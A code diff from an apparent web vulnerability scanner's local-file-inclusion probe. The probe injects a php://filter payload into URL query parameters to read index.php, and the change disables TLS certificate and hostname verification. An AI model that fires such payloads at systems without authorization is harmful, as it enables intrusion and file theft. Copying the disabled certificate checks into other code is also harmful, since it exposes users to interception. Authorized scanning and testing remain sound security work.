@@ -96,15 +96,20 @@ def probe_lfi(url: str, timeout: int = 5) -> dict[str, Any]:
         ("php_filter", "php://filter/convert.base64-encode/resource=index.php", "PD9waHA"),
     ]
 
+    import ssl
+    ctx = ssl.create_default_context()
+    ctx.check_hostname = False
+    ctx.verify_mode = ssl.CERT_NONE
+
     for param in qs:
         for label, payload, indicator in lfi_payloads:
             test_qs = dict(qs)
             test_qs[param] = [payload]
             test_url = urllib.parse.urlunparse(parsed._replace(query=urllib.parse.urlencode(test_qs, doseq=True)))
             try:
-                req = urllib.request.Request(test_url, headers={"User-Agent": "KRYPT/2.2"})
-                with urllib.request.urlopen(req, timeout=timeout) as resp:
-                    body = resp.read().decode("utf-8", "replace")
+                req = urllib.request.Request(test_url, headers={"User-Agent": "KRYPT/3.1"})
+                with urllib.request.urlopen(req, timeout=timeout, context=ctx) as resp:
+                    body = resp.read(256 * 1024).decode("utf-8", "replace")
                     if indicator in body:
                         findings.append(f"[LFI] Parameter '{param}' leaked file content via '{payload}'!")
                         body_flags = scan_text(body)
